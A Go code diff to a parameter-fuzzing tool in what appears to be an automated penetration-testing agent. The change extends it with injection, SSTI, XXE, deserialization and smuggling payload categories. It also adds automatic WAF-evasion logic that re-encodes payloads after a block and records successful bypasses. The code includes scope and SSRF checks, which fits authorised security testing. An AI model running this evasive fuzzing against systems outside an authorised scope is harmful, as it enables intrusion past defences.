-			"param_name":      str("要变异测试的参数名（JSON 模式支持点分路径如 user.id 或 items.0.price）"),
-			"param_in":        str("参数位置：query|form|json（默认 query）"),
-			"raw_body":        str("JSON 或 Form 报文模板（配合 json/form 模式使用）"),
-			"base_value":      str("参数基线正常值（如 1、test）"),
-			"category":        str("变异模式：all|type_confusion|boundary|syntax|traversal（默认 all）"),
-			"custom_payloads": map[string]any{"type": "array", "items": map[string]any{"type": "string"}, "description": "自定义附加变异载荷清单"},
-			"method":          str("HTTP 方法：GET|POST|PUT|PATCH（默认 GET）"),
-			"session":         str("复用会话名称（默认 default）"),
+			"url":                str("目标端点完整 URL"),
+			"param_name":         str("要变异测试的参数名（JSON 模式支持点分路径如 user.id 或 items.0.price）"),
+			"param_in":           str("参数位置：query|form|json|xml|multipart|header|cookie|path（默认 query）"),
+			"raw_body":           str("JSON、XML 或 Form 报文模板（配合 json/xml/form 模式使用）"),
+			"base_value":         str("参数基线正常值（如 1、test）"),
+			"category":           str("变异模式：all|type_confusion|nosql|boundary|syntax|injection|ssti_escape|traversal|waf_bypass|parser_diff|mass_assignment|xxe|deserialization|prototype_pollution|header_override|hpp_smuggle|crlf|smuggling|jwt_attack（默认 all）"),
+			"custom_payloads":    map[string]any{"type": "array", "items": map[string]any{"type": "string"}, "description": "自定义附加变异载荷清单"},
+			"method":             str("HTTP 方法：GET|POST|PUT|PATCH（默认 GET）"),
+			"session":            str("复用会话名称（默认 default）"),
+			"route_through_burp": boolp("是否经 Burp Proxy (:8080) 发送以便进入 Proxy History/Scanner（配置了 BURP_PROXY_URL/BURP_HOST 时默认 true）"),
 		}, "url", "param_name"),
-		func(_ context.Context, in json.RawMessage) (actool.Result, error) {
+		func(ctx context.Context, in json.RawMessage) (actool.Result, error) {
 			var args struct {
-				URL            string   `json:"url"`
-				ParamName      string   `json:"param_name"`
-				ParamIn        string   `json:"param_in"`
-				RawBody        string   `json:"raw_body"`
-				BaseValue      string   `json:"base_value"`
-				Category       string   `json:"category"`
-				CustomPayloads []string `json:"custom_payloads"`
-				Method         string   `json:"method"`
-				Session        string   `json:"session"`
+				URL              string   `json:"url"`
+				ParamName        string   `json:"param_name"`
+				ParamIn          string   `json:"param_in"`
+				RawBody          string   `json:"raw_body"`
+				BaseValue        string   `json:"base_value"`
+				Category         string   `json:"category"`
+				CustomPayloads   []string `json:"custom_payloads"`
+				Method           string   `json:"method"`
+				Session          string   `json:"session"`
+				RouteThroughBurp *bool    `json:"route_through_burp"`
 			}
 			if err := json.Unmarshal(in, &args); err != nil {
 				return toolErrorf("参数解析失败: %v", err), nil
 			}
-
-			targetURL := strings.TrimSpace(args.URL)
-			if allowed, reason := t.checkTaskScope(targetURL); !allowed {
-				return toolError("【范围安全拦截】" + reason), nil
-			}
-
-			state := getTaskSessionClient(t.taskID, args.Session, 12*time.Second)
 
 			paramIn := strings.ToLower(args.ParamIn)
 			if paramIn == "" {
@@ -1683,12 +2662,26 @@ func (t *ToolSet) fuzzParam() actool.CoreTool {
 			}
 			method := strings.ToUpper(args.Method)
 			if method == "" {
-				if paramIn == "json" || paramIn == "form" {
+				if paramIn == "json" || paramIn == "form" || paramIn == "xml" || paramIn == "multipart" {
 					method = "POST"
 				} else {
 					method = "GET"
 				}
 			}
+			targetURL := strings.TrimSpace(args.URL)
+			releaseSlot, pErr := t.preflightProgramHTTP(ctx, method, targetURL)
+			if pErr != nil {
+				return toolError("【范围安全拦截】" + pErr.Error()), nil
+			}
+			defer releaseSlot()
+
+			proxyURL := resolveSessionProxyURL(args.RouteThroughBurp)
+			if proxyURL != "" {
+				if err := verifyProxiedTargetIPs(ctx, t.taskID, targetURL); err != nil {
+					return toolError("【代理目标 SSRF 拦截】" + err.Error()), nil
+				}
+			}
+			state := getTaskSessionClientWithProxy(t.taskID, args.Session, 12*time.Second, proxyURL)
 
 			category := args.Category
 			if category == "" {
@@ -1696,21 +2689,82 @@ func (t *ToolSet) fuzzParam() actool.CoreTool {
 			}
 
 			mutations := generateMutations(category, args.CustomPayloads)
-
-			// 1. 基线请求
-			baselineStart := time.Now()
-			baseReq, _ := http.NewRequest(method, targetURL, nil)
-			if paramIn == "json" && args.RawBody != "" {
-				baseReq, _ = http.NewRequest(method, targetURL, strings.NewReader(args.RawBody))
-				baseReq.Header.Set("Content-Type", "application/json")
+			tb := GetTaskBlackboard(t.taskID)
+			hostIntel := tb.QueryHostIntelligence(extractHostFromRawURL(targetURL), targetURL)
+			seenAdaptive := map[string]bool{}
+			for _, m := range mutations {
+				seenAdaptive[fmt.Sprintf("%v", m)] = true
 			}
+			// Prioritize swarm-learned winning bypasses for this host/WAF right at the front.
+			if hostIntel.KnownWAF != "" || len(hostIntel.WinningBypasses) > 0 {
+				var front []any
+				for _, wb := range hostIntel.WinningBypasses {
+					if wb.Encoding != "" {
+						for _, baseCand := range payload.SynthesizeAdaptivePayloads(payload.AdaptiveSpec{
+							VulnClass: "sqli",
+							WAFVendor: hostIntel.KnownWAF,
+							BaseValue: args.BaseValue,
+						}) {
+							encP := payload.TransformWebPayload(baseCand.Payload, wb.Encoding)
+							if !seenAdaptive[encP] {
+								seenAdaptive[encP] = true
+								front = append(front, encP)
+							}
+						}
+					}
+					if wb.HeaderTrick != "" && strings.Contains(wb.HeaderTrick, ":") {
+						hk, hv, _ := strings.Cut(wb.HeaderTrick, ":")
+						front = append(front, map[string]any{"_header": strings.TrimSpace(hk), "_value": strings.TrimSpace(hv)})
+					}
+				}
+				if len(front) > 0 {
+					mutations = append(front, mutations...)
+				}
+			}
+
+			// 1. 基线请求 (使用 BaseValue 建立真实正常行为基线 + 快速栈指纹采样)
+			baselineStart := time.Now()
+			baseURL := targetURL
+			var baseReq *http.Request
+			if strings.TrimSpace(args.BaseValue) != "" {
+				if paramIn == "json" {
+					var doc any = map[string]any{}
+					if strings.TrimSpace(args.RawBody) != "" {
+						_ = json.Unmarshal([]byte(args.RawBody), &doc)
+					}
+					doc = setJSONPath(doc, args.ParamName, args.BaseValue)
+					jb, _ := json.Marshal(doc)
+					baseReq, _ = http.NewRequest(method, baseURL, bytes.NewReader(jb))
+					baseReq.Header.Set("Content-Type", "application/json")
+				} else if paramIn == "form" {
+					fv := url.Values{}
+					fv.Set(args.ParamName, args.BaseValue)
+					baseReq, _ = http.NewRequest(method, baseURL, strings.NewReader(fv.Encode()))
+					baseReq.Header.Set("Content-Type", "application/x-www-form-urlencoded")
+				} else if u, uerr := url.Parse(baseURL); uerr == nil && u != nil {
+					q := u.Query()
+					q.Set(args.ParamName, args.BaseValue)
+					u.RawQuery = q.Encode()
+					baseURL = u.String()
+				}
+			}
+			if baseReq == nil {
+				baseReq, _ = http.NewRequest(method, baseURL, nil)
+				if paramIn == "json" && args.RawBody != "" {
+					baseReq, _ = http.NewRequest(method, baseURL, strings.NewReader(args.RawBody))
+					baseReq.Header.Set("Content-Type", "application/json")
+				}
+			}
+			prepareSessionHTTPRequest(baseReq, state, nil, false)
 			baseResp, err := state.client.Do(baseReq)
 			baseStatus := 0
 			baseLen := 0
+			stackHint := ""
 			baseDuration := time.Since(baselineStart).Milliseconds()
 			if err == nil {
 				baseStatus = baseResp.StatusCode
-				b, _ := io.ReadAll(baseResp.Body)
+				stackHint = strings.ToLower(strings.TrimSpace(baseResp.Header.Get("Server") + " " + baseResp.Header.Get("X-Powered-By")))
+				b, _, _ := readBoundedHTTPBody(baseResp, 128*1024, 1500*time.Millisecond)
 				baseLen = len(b)
 				baseResp.Body.Close()
 			}
@@ -1726,67 +2780,240 @@ func (t *ToolSet) fuzzParam() actool.CoreTool {
 			}
 
 			anomalies := []Anomaly{}
+			wafAdapted := false
+			adaptiveAdded := 0
+			lastBypassTrigger := ""
 
-			for _, p := range mutations {
+			for idx := 0; idx < len(mutations); idx++ {
+				p := mutations[idx]
 				var req *http.Request
 				payloadDesc := fmt.Sprintf("%v", p)
 
-				if paramIn == "query" {
-					u, _ := url.Parse(targetURL)
-					if u != nil {
-						q := u.Query()
-						q.Set(args.ParamName, fmt.Sprintf("%v", p))
-						u.RawQuery = q.Encode()
-						req, _ = http.NewRequest(method, u.String(), nil)
+				if mMap, ok := p.(map[string]any); ok {
+					if hName, hasH := mMap["_header"].(string); hasH && hName != "" {
+						hVal := fmt.Sprintf("%v", mMap["_value"])
+						req, _ = http.NewRequest(method, targetURL, nil)
+						if req != nil {
+							req.Header.Set(hName, hVal)
+						}
+					} else if hppVals, hasHPP := mMap["_hpp"].([]string); hasHPP && len(hppVals) > 0 {
+						if u, perr := url.Parse(targetURL); perr == nil && u != nil {
+							q := u.Query()
+							q.Del(args.ParamName)
+							for _, hv := range hppVals {
+								q.Add(args.ParamName, hv)
+							}
+							u.RawQuery = q.Encode()
+							req, _ = http.NewRequest(method, u.String(), nil)
+						}
 					}
-				} else if paramIn == "json" {
-					var jsonObj any
-					if args.RawBody != "" {
-						_ = json.Unmarshal([]byte(args.RawBody), &jsonObj)
+				}
+
+				if req == nil {
+					switch paramIn {
+					case "query":
+						if u, perr := url.Parse(targetURL); perr == nil && u != nil {
+							valStr := fmt.Sprintf("%v", p)
+							if strings.Contains(valStr, "%") {
+								q := u.Query()
+								q.Del(args.ParamName)
+								rest := q.Encode()
+								pair := url.QueryEscape(args.ParamName) + "=" + strings.ReplaceAll(strings.ReplaceAll(valStr, " ", "%20"), "&", "%26")
+								if rest != "" {
+									u.RawQuery = rest + "&" + pair
+								} else {
+									u.RawQuery = pair
+								}
+							} else {
+								q := u.Query()
+								q.Set(args.ParamName, valStr)
+								u.RawQuery = q.Encode()
+							}
+							req, _ = http.NewRequest(method, u.String(), nil)
+						}
+					case "path":
+						if u, perr := url.Parse(targetURL); perr == nil && u != nil {
+							seg := strings.ReplaceAll(fmt.Sprintf("%v", p), " ", "%20")
+							u.Path = strings.TrimRight(u.Path, "/") + "/" + strings.TrimLeft(seg, "/")
+							req, _ = http.NewRequest(method, u.String(), nil)
+						}
+					case "json":
+						var jsonObj any
+						if args.RawBody != "" {
+							_ = json.Unmarshal([]byte(args.RawBody), &jsonObj)
+						}
+						if jsonObj == nil {
+							jsonObj = make(map[string]any)
+						}
+						modified := setJSONPath(jsonObj, args.ParamName, p)
+						mBytes, _ := json.Marshal(modified)
+						req, _ = http.NewRequest(method, targetURL, bytes.NewReader(mBytes))
+						req.Header.Set("Content-Type", "application/json")
+					case "xml":
+						xmlVal := fmt.Sprintf("%v", p)
+						bodyStr := xmlVal
+						if !strings.HasPrefix(strings.TrimSpace(xmlVal), "<?xml") && !strings.Contains(xmlVal, "<!DOCTYPE") {
+							tag := args.ParamName
+							if tag == "" {
+								tag = "param"
+							}
+							bodyStr = fmt.Sprintf("<root><%s>%s</%s></root>", tag, xmlVal, tag)
+						}
+						req, _ = http.NewRequest(method, targetURL, strings.NewReader(bodyStr))
+						req.Header.Set("Content-Type", "application/xml")
+					case "multipart":
+						var buf bytes.Buffer
+						mw := multipart.NewWriter(&buf)
+						_ = mw.WriteField(args.ParamName, fmt.Sprintf("%v", p))
+						_ = mw.Close()
+						req, _ = http.NewRequest(method, targetURL, &buf)
+						req.Header.Set("Content-Type", mw.FormDataContentType())
+					case "header":
+						req, _ = http.NewRequest(method, targetURL, nil)
+						if req != nil {
+							req.Header.Set(args.ParamName, fmt.Sprintf("%v", p))
+						}
+					case "cookie":
+						req, _ = http.NewRequest(method, targetURL, nil)
+						if req != nil {
+							req.AddCookie(&http.Cookie{Name: args.ParamName, Value: fmt.Sprintf("%v", p)})
+						}
+					default: // form respects configured method (POST/PUT/PATCH/DELETE)
+						data := url.Values{}
+						if args.RawBody != "" {
+							if baseV, perr := url.ParseQuery(args.RawBody); perr == nil {
+								data = baseV
+							}
+						}
+						data.Set(args.ParamName, fmt.Sprintf("%v", p))
+						req, _ = http.NewRequest(method, targetURL, strings.NewReader(data.Encode()))
+						req.Header.Set("Content-Type", "application/x-www-form-urlencoded")
 					}
-					if jsonObj == nil {
-						jsonObj = make(map[string]any)
-					}
-					modified := setJSONPath(jsonObj, args.ParamName, p)
-					mBytes, _ := json.Marshal(modified)
-					req, _ = http.NewRequest(method, targetURL, bytes.NewReader(mBytes))
-					req.Header.Set("Content-Type", "application/json")
-				} else { // form
-					data := url.Values{}
-					data.Set(args.ParamName, fmt.Sprintf("%v", p))
-					req, _ = http.NewRequest("POST", targetURL, strings.NewReader(data.Encode()))
-					req.Header.Set("Content-Type", "application/x-www-form-urlencoded")
 				}
 
 				if req == nil {
 					continue
 				}
+				iterRel, iterErr := t.preflightProgramHTTP(ctx, req.Method, req.URL.String())
+				if iterErr != nil {
+					continue
+				}
+				prepareSessionHTTPRequest(req, state, nil, false)
 
 				t0 := time.Now()
 				resp, err := state.client.Do(req)
+				iterRel()
 				dur := time.Since(t0).Milliseconds()
 				if err != nil {
 					continue
 				}
-				body, _ := io.ReadAll(io.LimitReader(resp.Body, 128*1024))
+				body, _, _ := readBoundedHTTPBody(resp, 256*1024, 1500*time.Millisecond)
+				respHeaders := resp.Header
 				resp.Body.Close()
 
 				delta := len(body) - baseLen
 				clue := ""
 				severity := "INFO"
-				bodyStr := strings.ToLower(string(body))
+				rawBody := string(body)
+				bodyStr := strings.ToLower(rawBody)
+
+				if resp.StatusCode == 429 {
+					tb.RecordAttemptOutcome(AttemptOutcome{
+						Host:            extractHostFromRawURL(targetURL),
+						EndpointPattern: targetURL,
+						ToolName:        "fuzz_param",
+						Class:           FailRateLimited,
+						Success:         false,
+						ErrorSample:     fmt.Sprintf("HTTP 429 on %s", args.ParamName),
+					})
+					time.Sleep(250 * time.Millisecond)
+				} else if (resp.StatusCode == 403 || resp.StatusCode == 406) && !wafAdapted && baseStatus != 403 && baseStatus != 406 {
+					wafAdapted = true
+					hdrMap := map[string]string{}
+					for hk, hv := range respHeaders {
+						if len(hv) > 0 {
+							hdrMap[hk] = hv[0]
+						}
+					}
+					fc := ClassifyFailure(resp.StatusCode, hdrMap, rawBody)
+					lastBypassTrigger = fc.WAFVendor
+					tb.RecordAttemptOutcome(AttemptOutcome{
+						Host:            extractHostFromRawURL(targetURL),
+						WAFVendor:       fc.WAFVendor,
+						EndpointPattern: targetURL,
+						ToolName:        "fuzz_param",
+						Class:           fc.Class,
+						Success:         false,
+						Technique:       payloadDesc,
+						ErrorSample:     fmt.Sprintf("HTTP %d (%s)", resp.StatusCode, fc.WAFVendor),
+					})
+					for _, cls := range []string{"sqli", "xss", "rce", "traversal", "ssrf", "deserialization", "prototype_pollution", "crlf"} {
+						for _, cand := range payload.SynthesizeAdaptivePayloads(payload.AdaptiveSpec{
+							VulnClass: cls,
+							WAFVendor: fc.WAFVendor,
+							StackHint: stackHint,
+							BaseValue: args.BaseValue,
+						}) {
+							if adaptiveAdded >= 96 {
+								break
+							}
+							if !seenAdaptive[cand.Payload] {
+								seenAdaptive[cand.Payload] = true
+								mutations = append(mutations, cand.Payload)
+								adaptiveAdded++
+							}
+							for _, enc := range []string{"double_url", "chunked_comment", "unicode_fullwidth"} {
+								if adaptiveAdded >= 96 {
+									break
+								}
+								encP := payload.TransformWebPayload(cand.Payload, enc)
+								if encP != "" && !seenAdaptive[encP] {
+									seenAdaptive[encP] = true
+									mutations = append(mutations, encP)
+									adaptiveAdded++
+								}
+							}
+						}
+					}
+				} else if wafAdapted && resp.StatusCode >= 200 && resp.StatusCode < 300 && resp.StatusCode != 403 {
+					tb.RecordAttemptOutcome(AttemptOutcome{
+						Host:            extractHostFromRawURL(targetURL),
+						WAFVendor:       lastBypassTrigger,
+						EndpointPattern: targetURL,
+						ToolName:        "fuzz_param",
+						Class:           FailWAFBlock,
+						Success:         true,
+						Technique:       payloadDesc,
+					})
+				}
 
 				if resp.StatusCode != baseStatus && baseStatus != 0 {
 					if resp.StatusCode == 500 {
 						severity = "HIGH"
 						clue = fmt.Sprintf("后端抛出 500 未捕获异常（基线: %d）", baseStatus)
-					} else if baseStatus == 403 && resp.StatusCode == 200 {
+					} else if (baseStatus == 401 || baseStatus == 403) && resp.StatusCode == 200 {
 						severity = "CRITICAL"
-						clue = "鉴权状态绕过：由 403 跃迁为 200 OK！"
+						clue = fmt.Sprintf("鉴权状态绕过：由 %d 跃迁为 200 OK！", baseStatus)
 					} else {
 						severity = "MEDIUM"
 						clue = fmt.Sprintf("状态码异变 (%d -> %d)", baseStatus, resp.StatusCode)
 					}
+				}
+
+				if (strings.Contains(rawBody, "9801547") && !strings.Contains(payloadDesc, "9801547")) ||
+					((strings.Contains(payloadDesc, "{{7*7}}") || strings.Contains(payloadDesc, "${7*7}") || strings.Contains(payloadDesc, "<%= 7*7 %>")) &&
+						strings.Contains(rawBody, "49") && !strings.Contains(payloadDesc, "49")) {
+					severity = "CRITICAL"
+					clue += " [SSTI 模板算术求值执行]"
+				}
+
+				if strings.Contains(rawBody, "artex_xss_canary") && !strings.Contains(rawBody, "&lt;svg") {
+					severity = "HIGH"
+					clue += " [未转义 XSS Canary 反射]"
+				}
+				if respHeaders != nil && respHeaders.Get("X-Artex-CRLF") == "1" {
+					severity = "HIGH"
+					clue += " [CRLF 响应头拆分注入]"
 				}
 
 				if dur > baseDuration+3500 {
@@ -1794,14 +3021,16 @@ func (t *ToolSet) fuzzParam() actool.CoreTool {
 					clue += fmt.Sprintf(" [时间盲注延时嫌疑: +%dms]", dur-baseDuration)
 				}
 
-				if strings.Contains(bodyStr, "syntax error") || strings.Contains(bodyStr, "fatal error") || strings.Contains(bodyStr, "sql") || strings.Contains(bodyStr, "stacktrace") || strings.Contains(bodyStr, "exception") {
-					severity = "HIGH"
-					clue += " [敏感报错与堆栈泄露]"
+				if strings.Contains(bodyStr, "syntax error") || strings.Contains(bodyStr, "fatal error") || strings.Contains(bodyStr, "sql") || strings.Contains(bodyStr, "stacktrace") || strings.Contains(bodyStr, "exception") || strings.Contains(bodyStr, "unserialize()") || strings.Contains(bodyStr, "objectinputstream") {
+					if severity == "INFO" || severity == "MEDIUM" || severity == "LOW" {
+						severity = "HIGH"
+					}
+					clue += " [敏感报错与堆栈/反序列化泄露]"
 				}
 
-				if strings.Contains(bodyStr, "root:x:") || strings.Contains(bodyStr, "[extensions]") {
+				if strings.Contains(bodyStr, "root:x:") || strings.Contains(bodyStr, "[extensions]") || strings.Contains(bodyStr, "uid=") {
 					severity = "CRITICAL"
-					clue += " [敏感文件成功读取回显]"
+					clue += " [敏感文件读取或命令执行回显]"
 				}
 
 				if clue == "" && absInt(delta) > 150 {
@@ -1828,10 +3057,59 @@ func (t *ToolSet) fuzzParam() actool.CoreTool {
 				return rank[anomalies[i].Severity] > rank[anomalies[j].Severity]
 			})
 
+			clueSeen := map[string]bool{}
+			for _, an := range anomalies {
+				if an.Severity != "CRITICAL" && an.Severity != "HIGH" {
+					continue
+				}
+				dedupClue := an.Severity + "|" + an.Clue
+				if clueSeen[dedupClue] {
+					continue
+				}
+				clueSeen[dedupClue] = true
+				pClass := ClassInfoLeak
+				if strings.Contains(an.Clue, "鉴权") {
+					pClass = ClassAuthBypass
+				} else if strings.Contains(an.Clue, "SSTI") {
+					pClass = ClassCodeExecution
+				} else if strings.Contains(an.Clue, "敏感文件") {
+					pClass = ClassArbitraryRead
+				}
+				t.persistPrimitive(0, Primitive{
+					Class:      pClass,
+					Name:       fmt.Sprintf("fuzz_param %s anomaly on %s [%s]", an.Severity, targetURL, args.ParamName),
+					Confidence: "observed",
+					Yields: []Capability{
+						{Type: "ANOMALY", Key: strings.ToUpper(paramIn), Value: an.PayloadDescription},
+					},
+					Context: map[string]any{
+						"url":         targetURL,
+						"param":       args.ParamName,
+						"clue":        an.Clue,
+						"status":      an.StatusCode,
+						"source_tool": "fuzz_param",
+					},
+				}, false)
+				if rt := t.CRSRuntime(); rt != nil {
+					rt.QueueHTTPSeed(CRSSeedPayload{
+						Kind:      "http",
+						SinkClass: "FUZZ_PARAM",
+						Method:    method,
+						Path:      targetURL,
+						Param:     args.ParamName,
+						Pattern:   an.PayloadDescription,
+						Source:    "fuzz_param",
+					})
+				}
+			}
+
 			return jsonResult(map[string]any{
 				"target_url":       targetURL,
 				"parameter":        args.ParamName,
 				"param_location":   paramIn,
+				"base_status":      baseStatus,
+				"stack_hint":       stackHint,
+				"waf_adapted":      wafAdapted,
 				"tested_mutations": len(mutations),
 				"anomalies_count":  len(anomalies),
 				"anomalies":        anomalies,
